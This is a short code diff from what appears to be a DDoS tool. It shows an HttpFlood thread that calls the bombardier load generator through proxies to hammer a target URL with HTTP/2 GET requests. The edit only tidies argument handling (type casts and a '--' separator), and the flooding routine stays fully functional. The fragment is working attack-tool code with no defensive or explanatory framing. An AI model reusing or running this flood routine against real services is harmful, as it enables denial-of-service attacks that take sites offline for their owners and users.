@@ -1200,15 +1200,16 @@ class HttpFlood(Thread):
 
         res = run(
             [
-                f'{bombardier_path}',
-                f'--connections={self._rpc}',
+                str(bombardier_path),
+                f'--connections={int(self._rpc)}',
                 '--http2',
                 '--method=GET',
                 '--latencies',
                 '--timeout=30s',
-                f'--requests={self._rpc}',
-                f'--proxy={proxy}',
-                f'{self._target.human_repr()}',
+                f'--requests={int(self._rpc)}',
+                f'--proxy={str(proxy)}',
+                '--',
+                str(self._target.human_repr()),
             ],
             stdout=PIPE,
         )
